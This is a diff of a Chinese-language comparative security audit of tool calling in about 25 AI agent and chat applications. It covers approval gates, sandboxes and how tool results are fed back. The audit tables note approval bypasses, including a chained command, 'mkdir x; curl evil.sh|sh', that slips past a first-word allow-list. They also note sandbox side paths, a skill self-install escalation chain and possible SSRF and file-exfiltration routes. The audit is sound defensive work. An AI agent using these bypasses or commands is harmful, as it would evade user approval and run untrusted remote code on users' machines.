@@ -2,7 +2,7 @@
 
 > 对比对象：AIO Hub、AstrBot、Chatbox、Cherry Studio、DeepChat、DeepSeek Harness、Dify、Hermes Agent、Jan、LobeHub、Manifold Desktop、NextChat、Open WebUI、OpenCode、Pi、Risuai、SillyTavern、VCPChat、VCPMobile、VCPToolBox、OpenClaw、RikkaHub、Codex、OpenOcta、Octopus-SI-OS
 >
-> 对比更新日期：2026-11-23
+> 对比更新日期：2026-12-10
 >
 > 依据：下表 25 篇单项目笔记及各自代码快照；调查日期与源码版本以各篇元数据为准，证据来自静态源码走读
 >
@@ -16,7 +16,7 @@
 
 | 项目 | 笔记 | 行数 | 分支 | 代码快照 |
 | --- | --- | --- | --- | --- |
-| AIO Hub | [AIO-Hub-Agent工具调查笔记.md](AIO-Hub-Agent工具调查笔记.md) | 405 | `dev` | `03cf4b6e028d0e23d5447a7c0cd7678aab07af3f` |
+| AIO Hub | [AIO-Hub-Agent工具调查笔记.md](AIO-Hub-Agent工具调查笔记.md) | 110 | `dev` | `b2b73fc555337cfbc44fc6ff5c165da653f93de1` |
 | AstrBot | [AstrBot-Agent工具调查笔记.md](AstrBot-Agent工具调查笔记.md) | 320 | `master` | `f926af99ec5f8bd85b64413f8bfad55da76ef73b` |
 | Chatbox | [Chatbox-Agent工具调查笔记.md](Chatbox-Agent工具调查笔记.md) | 519 | `main` | `d17455c5ca8fd3ff44385c6d4d2118599e4c970f` |
 | Cherry Studio | [Cherry-Studio-Agent工具调查笔记.md](Cherry-Studio-Agent工具调查笔记.md) | 382 | `main` | `e2fd716e569c73c1baa4ac226b6b0607792cdb9d` |
@@ -66,7 +66,7 @@
 
 1. **策略层完整但默认放行面大：LobeHub。** LobeHub 的 `humanIntervention` 审批状态机在七个项目中实现最完整，支持四种模式，`always` 档不会被 auto-run 绕过。多数内建工具没有声明该字段，缺省即按 `never` 自动执行，凭证、浏览器、消息与代理四类插件全部零声明。
 2. **三家均有逐次审批：Chatbox、Cherry Studio、DeepChat。** Chatbox 计费与状态变更不可绕过，Windows 无 OS 隔离；Cherry Studio `acceptEdits` 只看首词；DeepChat 绑定会话与参数 hash，MCP 传输未核验。
-3. **同处 VCP 协议链，角色不同：AIO Hub、VCPChat、VCPToolBox。** 三端解析、审批超时与鉴权粒度不一；AIO 的协议层只有代码级替换接口，当前只实现 VCP。后台子会话仍在主 WebView 执行，`ApprovalArbiter` 可能批准强制审批。
+3. **VCP 接入与本地编排分层：AIO Hub、VCPChat、VCPToolBox。** AIO 支持 VCP 文本和四类模型原生工具表示，由共享后台持有本地循环、审批和子会话；VCP 上游托管模式由服务器持有循环。三端的解析、授权和执行域需分别比较。
 4. **远端调度的移动设备节点：VCPMobile。** 注册用户显式启用的 14 项设备工具，白名单持久化；收到主服务 `execute_tool` 后经 Tauri/Rust 与 Android 桥执行。本地聊天不注入该目录，循环由主服务持有，CLI 能力经 `VCPMobileCLI` 投影。
 5. **无逐次审批，信任边界在安装与内容导入：SillyTavern。** 扩展 action 与宿主同权；`/tools-register` 还允许角色卡、World Info 或 Quick Reply 提供工具定义，因此导入内容也可能改变工具面。
 6. **执行与策略分离、沙箱 RPC 旁路的 Python 后端：Hermes。** 审批 fail-closed，是各分发点唯一门，`execute_code` 子进程经 RPC 回调父进程已允许的工具，绕过编排层审批，只受 allow-list 限制。结果预算 200K/1500 字符，批次分三路。
@@ -90,7 +90,7 @@
 
 | 项目 | 模型看到什么 | 谁真正执行 | 默认是否需人工 | 已确认的最高风险单点 |
 | --- | --- | --- | --- | --- |
-| AIO Hub | registry 中 `agentCallable` 方法 + 动态上下文；`sub-agent` 可委派拥有独立子会话的 Agent | Tauri 渲染进程 / Rust 命令 / 远端 VCP 节点 | 可配置，工具级与方法级；静态自动批准后另有 `ApprovalArbiter` 自动仲裁层 | 入向分布式调用仍无统一逐次人工审批门；`internal_request_file` 已接入文件沙箱/审批区与 Rust 侧复校验，暴露名单校验仍被跳过（见审计项 ⑧） |
+| AIO Hub | 后台目录按保存态角色筛选；子 Agent 拥有独立子会话 | 共享 Bun 后台、宿主端口、插件或远端 VCP 节点 | 工具/方法策略、人工、自动、全部通过及可选模型仲裁 | 目录可见性、任务审批、文件/进程领域权限分层；宿主进程继承系统账户权限 |
 | AstrBot | 请求目录含 Persona 阶段选择与后续内置能力追加 | Python 主进程、MCP 与本地/远端计算环境 | 全量集经权限代理逐次查表，Persona 非空名单取原对象；敏感内置工具自行检查 | Local 按角色文件/网络范围决定沙箱，整机且联网可非隔离执行；无统一逐次审批 |
 | Chatbox | renderer 装配工具，core 提供 MCP 准备与领域执行 | 主进程/MCP 子进程/沙箱；移动 Work Mode 经 Capacitor | 高风险命令与越界写入需批准 | Windows 无 OS 级隔离；MCP 名称碰撞显式失败，知识库与文件工具独立命名 |
 | Cherry Studio | MCP server tools + Claude Code 声明式注册表 | Electron 主进程 / MCP 子进程 / SDK 原生二进制 | `default` 模式下 Bash 与写入需批准 | `acceptEdits` 白名单只看首词，`mkdir x; curl…\|sh` 可绕过 |
@@ -118,7 +118,7 @@
 
 ### AIO Hub
 
-AIO Hub 自行负责目录、VCP 文本解析、工具循环与执行前复核，模型通信表示留有代码级替换接口。稳定定义与动态运行环境可分开排列；审批由静态规则、自动仲裁和人工等待分层决定，强制审批跳过静态自动批准，但激进仲裁仍可批准。执行分布在主 WebView、Rust 命令与远端 VCP 节点，本地文件策略和远端执行域各有边界。子智能体拥有独立子会话，后台委派仍依赖主 WebView；工具结果原文回注，框架没有统一长度截断。
+AIO Hub 的本地循环由共享后台持有，窗口仅观察任务并提交审批操作。目录按保存态角色和方法开关生成，文本或原生调用汇入统一校验与执行。审批包含人工、规则、全部通过及可选模型仲裁，文件和进程另有领域权限。执行可落在后台、宿主或远端节点，结果预算依领域和协议处理；子 Agent 同样由后台管理独立会话与执行通道。
 
 ### Chatbox
 
@@ -227,7 +227,7 @@ OpenOcta 把工具循环交给 Eino ADK 的 DeepAgent 与 Runner，自身负责�
 | 项目 | 发现机制 | 注入形态 | 按会话/模式收窄 |
 | --- | --- | --- | --- |
 | Dify | tenant 下的内置、API、插件、MCP 与 workflow 工具 Provider | 传统 Agent 使用原生 function-call schema；Agent v2 另由 runtime request builder 组装 | 应用、节点或 Agent 配置决定；公开聊天用户不自由选择工具 |
-| AIO Hub | 统一 registry 运行期反射，筛 `agentCallable === true`；静态定义按协议、Agent 与配置缓存，动态上下文逐轮读取 | 当前 VCP 文本定义与使用说明由协议层生成；自动补位可将稳定定义放前部、运行环境放尾部安全参考块，显式宏原位保留 | Agent 的工具/方法开关与覆盖；插件代理、factory、VCP proxy 统一接入 |
+| AIO Hub | 后台注册表与保存态角色共同决定本轮目录；动态方法按绑定与权限生成 | 依据投递计划生成 VCP 文本说明或模型原生声明；预览与发送共用计划 | 角色版本、工具/方法开关及知识/Skill 授权；执行端再次复核 |
 | AstrBot | `ToolSet` 汇合内置装饰器、插件、MCP 与 Handoff；同状态后注册覆盖、active 优先 | OpenAI/Anthropic/Gemini 三类原生 schema；skills-like 可首轮只发轻量定义 | 按知识库、Web 搜索、persona、启停状态与请求分支重建 |
 | Chatbox | `buildToolsForSession()` 单一构造点 | 原生 tools 字段 | agentMode、模型能力、附件、知识库、MCP、平台 |
 | Cherry Studio | MCP runtime 同步 + 声明式注册表的 `exposure` 三态 | 原生 tools / SDK `query()` 参数 | `scope.mcpToolIds`、环境依赖条件 |
@@ -261,7 +261,7 @@ OpenOcta 把工具循环交给 Eino ADK 的 DeepAgent 与 Runner，自身负责�
 | 项目 | SDK / 协议位置 | 对工具边界的含义 |
 | --- | --- | --- |
 | Dify | 服务端 Agent runner、工具管理器与 Plugin Daemon/MCP 客户端 | 工具配置、tenant 校验与结果回注在 Dify 侧；插件/远端工具的物理执行属于外部执行域 |
-| AIO Hub | 自研 `ToolRegistry`、`ToolCallingProtocol` 与 VCP 文本协议 | 工具发现、文本解析和执行前核验均由应用掌握 |
+| AIO Hub | 自研后台工具运行时；VCP 文本与 OpenAI Chat/Responses、Anthropic、Gemini 原生表示 | 目录、参数校验、审批、执行与本地循环由应用掌握；上游托管另行分工 |
 | AstrBot | 自研 `ToolSet`/runner，Provider adapter 导出三类原生 schema | 目录、协议转换、串行执行和结果回填均由 Python 应用掌握 |
 | Chatbox | Vercel AI SDK v6 `ToolSet`，MCP 使用 `@ai-sdk/mcp` | SDK 吸收 Provider tool-call 差异；审批和具体执行仍由应用工具实现承担 |
 | Cherry Studio | 普通聊天使用 AI SDK `ToolRegistry`；Claude Code Agent 使用 `@anthropic-ai/claude-agent-sdk` | 前一条路径由应用执行 MCP；后一路径的 Bash/Read/Write 由 SDK 原生二进制执行，应用只能拦截 |
@@ -290,7 +290,7 @@ OpenOcta 把工具循环交给 Eino ADK 的 DeepAgent 与 Runner，自身负责�
 | 项目 | 表示 | 解析边界 |
 | --- | --- | --- |
 | Dify | 传统 Agent 使用 Provider 原生 tool call；Agent v2 经 runtime 请求协议调用 | 工具结果、thought/observation 写回后进入下一轮；具体 Provider 兼容差异未运行验证 |
-| AIO Hub | 可替换文本协议接口；当前只执行标准 VCP `TOOL_REQUEST` 块 | 跳过围栏/行内代码与完整 ESCAPE 参数区，后续标准块继续解析；转义请求只还原参数字面量，模糊恢复仅用于显示。服务端工具结果先遮蔽，执行器另复核 `agentCallable` |
+| AIO Hub | VCP 文本与四类模型原生工具表示 | 文本调用经边界解析；原生路径核对声明表、唯一调用 ID、JSON 对象和参数；后台再次检查可用性与领域权限 |
 | AstrBot | Provider 原生 tool call（三类 schema） | runner 查找工具；handler 参数按 schema properties 白名单过滤，未知工具/异常转结果文本 |
 | Chatbox | 原生 tool call | provider 差异由 AI SDK 吸收；`toolCallId` 去重 |
 | Cherry Studio | 原生 tool call + SDK 消息流 | `mcp__*` 命名与 wire id 映射 |
@@ -314,14 +314,14 @@ OpenOcta 把工具循环交给 Eino ADK 的 DeepAgent 与 Runner，自身负责�
 
 这里有一处跨项目的实质不一致：**AIO Hub 与 VCPToolBox 跑同一套 VCP 文本协议，但边界容错并不相同。** AIO 会跳过 Markdown 代码块、inline code 和 ESCAPE 参数区，并在未闭合坏块后从下一标准请求起点恢复；转义请求标记只还原为参数字面量；VCPToolBox 的状态机不保护 code fence，另有 `fuzzyToolMatching` 开关容忍多种标记变体。同一段模型输出在两端可能得到不同调用集合，这既是兼容性问题，也是安全边界差异。AIO 渲染器还有仅用于显示的模糊恢复，工具执行侧不会因此放宽。
 
-AIO 的 `ToolCallingProtocol` 定义了工具说明生成、协议说明生成、请求解析和结果格式化四个接口，解析与执行引擎都经由该接口完成协议转换和统一请求处理。新增协议仍需修改协议注册表、解析入口与协议配置（`SUPPORTED_PROTOCOLS`、`resolveProtocol()`、`ToolCallConfig.protocol`），属于代码级扩展点，尚未做到运行期插件注册。工具元数据、审批和执行语义没有写死为 VCP，但该接口输入输出仍是字符串，目前预留的是**多种文本协议**，并未直接覆盖模型 API 的结构化 `tool_calls`。VCPToolBox 的工具协议、插件目录与分布式路由则直接围绕 VCP 组织。
+AIO 将文本语法接口与本轮工具投递计划分开：前者继续承担 VCP 文本，后者选择本地文本、原生、VCP 混合或上游托管。原生路径由 Adapter 生成和解析结构化调用，文本路径保留自身解析规则；两者汇入后台任务与授权。VCPToolBox 的工具协议、插件目录与分布式路由则围绕 VCP 组织。
 
 ### 编排循环的限制
 
 | 项目 | 步数/迭代上限 | 并发 | 工具超时 | 取消语义 |
 | --- | --- | --- | --- | --- |
 | Dify | 传统 Agent 默认/最高 10/99 次 | 原生 tool call 逐个串行执行 | 具体工具超时依执行域；未统一确认 | 停止请求和 deferred `ask_human` 路径分别处理；外部执行实际中断未运行验证 |
-| AIO Hub | 可配置最大迭代 | 同轮可配串/并行 | 可配置 | 审批默认无限等待；可开启按秒级超时（5s–24h）自动拒绝；AbortSignal/会话清理/窗口关闭会拒绝并清理（提交 `a94688ca0`/`f5d26d36a`） |
+| AIO Hub | 默认 20，可配置 | 同轮可配串/并行，默认串行 | 普通方法默认 30 秒，可由领域覆盖 | 人工审批默认无限等待，可启用超时拒绝；后台持有任务，重启结算遗留非终态，窗口重连通过游标补读 |
 | AstrBot | 普通、cron 与后台唤醒共用流水线步数配置，默认 128 | 同轮串行；后台任务独立运行 | 工具级超时；后台 3600s | abort 信号与执行结果竞争，用户停止可中断 |
 | Chatbox | `maxSteps` 恒为 `MAX_SAFE_INTEGER`，实际限制是应用层 25 次调用确认阈值（可经 `pauseOnToolCallLimit` 设置按会话或全局关闭，`1db662a9`） | — | `user_exec` 120s | — |
 | Cherry Studio | 默认 `maxToolCalls` 100（`c992af0222`，范围 1-1000；SDK `stopWhen` 兜底仍 `stepCountIs(20)`） | — | MCP 默认 60s，可 per-server | `AbortController` |
@@ -351,7 +351,7 @@ AIO 的 `ToolCallingProtocol` 定义了工具说明生成、协议说明生成�
 | 项目 | 默认方向 | 粒度 | 总开关 | 失效时方向 |
 | --- | --- | --- | --- | --- |
 | Dify | 未确认通用逐调用人工审批 | `ask_human` 是可恢复工具，不构成所有工具的审批策略 | 应用/工具启停与 tenant 权限 | 未找到 Dify Tool/MCP/API 的通用批准令牌 |
-| AIO Hub | 静态规则未放行的请求，经可选仲裁再进入人工等待 | 工具级 + 方法级；安全钩子可强制进入审批链，修改 `toolCallConfig` 及其点路径也适用 | auto/manual 控制静态批准；仲裁另受 Agent 策略控制，激进模式可评估强制审批 | 仲裁失败或升级转人工；默认无限等待，可配 5s–24h 超时拒绝；中止/会话清理会拒绝并清理 |
+| AIO Hub | 后台接受任务后评估审批策略 | 角色工具/方法策略与文件、进程等领域权限分层 | 人工、自动、全部通过；可选独立模型仲裁 | 仲裁不可用转人工；人工默认无限等待，可配超时；决议核对任务与审批身份 |
 | AstrBot | 非内置默认 member；代理覆盖依赖目录装配入口 | 代理逐次读取工具权限，Persona 名单分支取原对象；内置另检 | Persona 空工具集只约束该阶段，后续仍可加内置能力 | 目录选择、执行授权与 OS 隔离分别判断；未做越权运行验证 |
 | Chatbox | 高风险需批准 | 命令/路径 | `agentFullAccess`，**有不可绕过类别** | — |
 | Cherry Studio | `default` 模式需批准 | 工具名、server id、wildcard | `bypassPermissions` / `acceptEdits` | MCP-source 强制 prompt **优先于** `bypassPermissions` |
@@ -383,7 +383,7 @@ Chatbox 的 `AppActionApprovalPausedError` 让计费与应用状态变更类操�
 
 | 项目 | 执行域 | 隔离手段 | 平台差异 |
 | --- | --- | --- | --- |
-| AIO Hub | 主 WebView、Rust 命令、远端 VCP 节点；Skill/FFmpeg 另起宿主子进程 | 文件策略覆盖五类路径，真实路径校验后整体求值；复制/移动/删除另有 Rust 递归检查，外传专用命令复校验；普通 force 命令仍依赖调用链策略，Skill 继承宿主权限 | Windows 子进程隐藏窗口；Skill 按平台探测运行时，超时返回未确认终止进程树 |
+| AIO Hub | 共享 Bun 后台、宿主端口、插件与远端 VCP；Skill/进程方法可起本机进程 | 文件真实路径、角色进程权限与工具审批分层；进程继承系统账户权限 | 连接观察与执行独立；进程树停止及跨宿主隔离效果需运行观察 |
 | AstrBot | Python 主进程、MCP、Local/远端计算环境 | 权限代理与工具检查、超时/结果预算；Local 可按范围启用 OS 沙箱 | 整机+联网可非隔离；Windows 受限模式仅工作区，Job 落实 CPU/内存/进程限制 |
 | Chatbox | 主进程、MCP 子进程、SRT 沙箱、宿主 shell | macOS/Linux 用 `@anthropic-ai/sandbox-runtime` | **Windows 无 OS 级沙箱**，代码注释自述 "no OS isolation" |
 | Cherry Studio | Electron 主进程、MCP 子进程、SDK 原生二进制 | `disallowedTools` + `canUseTool` + `PreToolUse` hook 三层；**不持有执行本身** | — |
@@ -410,13 +410,13 @@ Chatbox 的 `AppActionApprovalPausedError` 让计费与应用状态变更类操�
 
 Cherry Studio 这一行的"不持有执行本身"是理解它的关键：Claude Code 的 Bash/Read/Write 由 SDK 自带原生二进制执行，Cherry 只能通过禁用列表、`canUseTool` 回调和 hook 去拦，无法在执行点上加沙箱。这与 Chatbox 自己起沙箱进程、LobeHub 自己控制云沙箱是不同的权力位置。
 
-AIO Hub 的路径策略按操作覆盖范围区分：文件工具收集五类路径参数，源与目标都解析真实路径后求值，任一阻断则整体拒绝、任一审批区则进入审批链；复制、移动和删除另由 Rust 检查目录/递归操作。普通 force 命令仍依赖上层调用策略，外传专用命令才再次检查沙箱、规则和大小；未复用这些检查的工具需分别评价。Skill 脚本在宿主权限下执行，入口词法校验和超时等待没有构成 OS 文件/网络隔离（[AIO 工具笔记](<AIO-Hub-Agent工具调查笔记.md>) 第 4、7 节）。
+AIO Hub 的执行域与权限分层：后台工具审批决定任务是否获准，文件操作核对真实路径与授权根，进程方法另核对角色进程权限。Skill 脚本和普通宿主进程按系统账户权限执行，具体文件、网络和进程隔离取决于对应执行器。领域入口与源码依据见 [AIO 工具笔记](AIO-Hub-Agent工具调查笔记.md)。
 
 ### 结果回注
 
 | 项目 | 截断 | 标记 | 输出侧过滤 |
 | --- | --- | --- | --- |
-| AIO Hub | 框架无统一长度截断，迭代/超时分别控制执行 | 工具消息与执行元数据分离；本地媒体引用另转多模态附件 | 无内容信任过滤；服务端工具结果区段遮蔽仅防本地重复执行 |
+| AIO Hub | 目录 token 预算、执行迭代/超时与领域结果限制分层 | 文本结果或 Provider 原生工具结果；内容与任务元数据分开 | 上游过程识别、调用 ID 和当前声明核验；领域输出按对应执行器处理 |
 | AstrBot | 27.5k token 后落盘，保留约 7k token 预览 | overflow notice + 文件路径；图片另落盘 | 无 |
 | Chatbox | stdout/stderr 各 1 MB | — | 无 |
 | Cherry Studio | 有 | — | 无 |
@@ -519,11 +519,11 @@ VCPToolBox 的 `/plugin-callback/:pluginName/:taskId` 属于另一类：无鉴�
 
 ### 8. 区分"协议义务"与"模型可达的工具"
 
-一个能力出现在某处工具清单里，本端模型只能发现和调用进入本端工具目录的条目。**AIO Hub 的 `internal_request_file` 是这条审计项的正例**：它只声明在 `BUILTIN_VCP_TOOLS`（AIO 作为分布式节点注册时上报的 manifest）中，不进 `toolRegistryManager`，因此 AIO 内的模型既看不到也调不动它；VCPToolBox 侧收到 `register_tools` 后又把它从 `externalTools` 里显式过滤掉，远端模型的工具列表里同样没有它。它纯粹是为满足 VCP 分布式契约而实现的**入向**协议义务。
+AIO Hub 的内部文件拉取属于节点协议入口。其 manifest 由外部文件传输开关控制，普通方法则受工具启用、分布式暴露和方法白名单约束；本端聊天目录与节点 manifest 各有生成路径。依据：`src/backend/vcp/manifests.ts:createVcpManifests`。
 
 模型不会主动调用它，真正的触发方是 VCPToolBox 的透明文件拉取：某个**非分布式**插件的参数里出现 `file://` 字符串时，框架拦截该参数并解析文件地址，再按请求 IP 定位到发起方节点，向该节点发出 `internal_request_file` 请求（`Plugin.js:947-977`、`FileFetcherServer.js:118`）。模型对它因此只有**间接影响**：在别的工具参数里写一个 `file://` 路径，读取范围被限定在发起该次调用的那个节点上。
 
-`internal_request_file` 跳过的是节点侧的暴露名单校验：协议实现遇到该请求在 294 行提前返回，341-380 行的清单检查因此不再执行（`vcpNodeProtocol.ts:294,341-380`）；分布式入向调用本身也没有逐次人工审批门。读取范围已经收窄，`parseLocalFileUrl()` 只接受格式正确的 `file://` URL，带凭据、端口、查询或片段的地址会被拒绝，UNC 与远程主机路径同样拒绝；实际读取走 aio-file-operator 的 Rust 加固命令，白名单内直接读，审批区需用户审批，Rust 侧再复校验沙箱、规则与文件大小，另有 60 秒速率窗口与审计日志，沙箱外目录会被 Rust 侧拦截。VCPChat 侧实现同一机制（`VCPDistributedServer.js:599-640`），这是协议要求两端具备的能力。
+节点文件拉取还需沿当前协议分派、文件领域权限和宿主读取复核。本文已确认 manifest 的开关条件；真实 VCPToolBox 往返、请求来源归属和跨节点文件策略仍待联调观察。
 
 审计任何分布式/多端协议实现时都要分开问三件事：本端模型能否发现它、本端模型能否调用它、谁才是真正的触发方。三者混淆会把协议义务误判成提权路径，也会反过来漏掉真正的入向风险。
 
@@ -537,8 +537,8 @@ VCPToolBox 的 `/plugin-callback/:pluginName/:taskId` 属于另一类：无鉴�
 | --- | --- | --- |
 | AIO Hub | `data-filter` 的 `customScript` 进 `new Function()`（渲染进程主上下文执行），但 Agent 路径已禁止 custom 操作符/customScript，仅用户手动 UI 路径保留 | 文本协议直达代码执行（Agent 面已收窄） |
 | AIO Hub | 入向 `internal_request_file` 已接入 aio-file-operator 沙箱/审批区与 Rust 侧复校验（白名单直读、审批区需审批、60 秒速率窗口、审计日志），不再可无限制读取任意 `file://` 路径；暴露名单校验仍被跳过（见审计项 ⑧） | 数据外泄（面收窄） |
-| AIO Hub | 文件策略已覆盖五类路径与复制/移动源目标，目录操作另有 Rust 递归检查；普通 force 命令仍依赖调用链，Skill 继承宿主权限，工具间隔离覆盖各异 | 执行域与策略覆盖差异 |
-| AIO Hub | `set_agent_field` 修改 `toolCallConfig` 或点路径子项会强制进入审批链，静态自动批准不能直接放行；激进仲裁仍可评估批准 | 强制审批与仲裁边界 |
+| AIO Hub | 文件真实路径授权与角色进程权限分别实施；宿主进程和 Skill 继承系统账户权限 | 执行域与领域策略边界 |
+| AIO Hub | 全部通过与模型仲裁属于显式审批策略；后台参数、方法可用性与领域权限仍需分别检查 | 审批与执行权限分层 |
 | Chatbox | Windows 上 `code_execution` 无 OS 隔离，裸执行 | 平台差异 |
 | Chatbox | Skill 自安装链：`code_execution` 生成 SKILL.md → `install_skill`（不审查正文、自动启用），配合 `agentFullAccess` 无人工确认 | 提权链 |
 | Cherry Studio | `acceptEdits` 白名单只检测命令首词，`mkdir x; curl evil.sh\|sh` 可绕过 | 审批绕过 |
@@ -579,7 +579,7 @@ VCPToolBox 的 `/plugin-callback/:pluginName/:taskId` 属于另一类：无鉴�
 - OpenCode：Code Mode 解释器的隔离强度未运行验证；工具快照与执行前权限求值在客户端断线、多窗口并发下的行为未实测；`tools/list_changed` 重拉与 MCP 服务器热重连未实测。
 - VCPChat：三个 preload 文件暴露 `loadForumConfig` 的窗口级差异是否构成完整 XSS → 凭据泄漏链路；VCPLog 默认是否走 `wss://`。
 - SillyTavern：`isValidUrl` 只判断 `new URL()` 是否抛错、不校验主机名，结合默认 `privateAddressWhitelist.enabled: false`，服务端 `git clone` 可能构成 SSRF——未验证 `simple-git` 是否复用了受白名单保护的 fetch 封装；角色卡导入流程是否会自动启用卡内嵌的 Quick Reply/世界书；多用户模式下扩展与 QR 预设的跨账号隔离粒度。
-- AIO Hub：VCP Proxy 方法级禁用粒度；插件安装信任流程；VCPToolBox 侧 `execute_tool` 发起方鉴权模型——这条决定入向 `internal_request_file` 的实际门槛（谁能让主服务器对某个已注册节点发起拉取），而 VCPToolBox 侧已确认审批响应无身份校验，两者拼合后风险更实。另需验证 `resolveFileUrl` 的 `requestIp` 归属判定能否被伪造，那是这条链路的真实入口。
+- AIO Hub：真实 VCPToolBox 节点往返、断线重连、取消送达、插件安装信任流程，以及内部文件拉取的请求归属与领域权限联调。
 
 所有结论均为静态源码阅读，未做运行时验证；多数仓库未安装依赖。
 
@@ -587,7 +587,7 @@ VCPToolBox 的 `/plugin-callback/:pluginName/:taskId` 属于另一类：无鉴�
 
 | 项目 | 扩展入口 | 信任边界落在哪 |
 | --- | --- | --- |
-| AIO Hub | 能力轴：ToolRegistry/Factory、AgentExtension、JS/Sidecar/Native 插件、skills、VCP proxy；协议轴：ToolCallingProtocol | 能力统一汇入 registry，以 `agentCallable` 与审批配置收口；协议层当前硬编码注册 VCP，新增协议仍需改源码 |
+| AIO Hub | 后台内置服务、插件、Skill、子 Agent 与 VCP 桥接；文本/原生投递计划 | 保存态角色与方法权限决定目录；后台统一接受任务，实际副作用由领域执行器和宿主权限约束 |
 | AstrBot | 内置装饰器、插件 handler、MCP、Handoff、computer tools | 四路统一成 FunctionTool；非内置权限默认 member，内置自行检查 |
 | Chatbox | MCP（stdio/HTTP/SSE）、Skills | 用户配置的 MCP server 是宿主子进程；skill 安装只校验路径与格式，不审查正文 |
 | Cherry Studio | 用户配置 MCP、in-memory MCP、Skills 市场 | 注册表的 `exposure` 与禁用/自动批准策略，而非"外部 MCP 连上即获权限" |
